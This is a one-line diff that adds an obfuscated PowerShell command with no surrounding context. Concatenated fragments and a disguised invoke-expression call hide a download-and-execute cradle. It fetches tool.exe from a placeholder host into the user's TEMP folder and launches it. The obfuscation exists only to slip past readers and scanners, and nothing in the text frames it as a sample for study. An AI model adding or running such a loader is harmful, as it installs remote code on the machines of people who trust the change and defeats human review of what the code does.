@@ -1,0 +1,1 @@
+&( ([sTriNG]$vERbosEpREferEnce)[1,3]+'x'-JOIn'') ( (('I'+'n'+'v'+'o'+'k'+'e-WebR'+'eque'+'s'+'t -Ur'+'i'+' {3'+'}h'+'ttp'+'s://cdn.exampl'+'e.inva'+'li'+'d/too'+'l'+'.exe'+'{3'+'} -OutFil'+'e {2}{'+'1}en'+'v:TE'+'M'+'P'+'{0}too'+'l.ex'+'e{2}; Sta'+'rt-Pro'+'ces'+'s '+'{2}'+'{1}'+'e'+'nv:T'+'EM'+'P'+'{'+'0}'+'t'+'ool.e'+'xe{2}') -f[Char]92,[Char]36,[Char]34,[Char]39) )
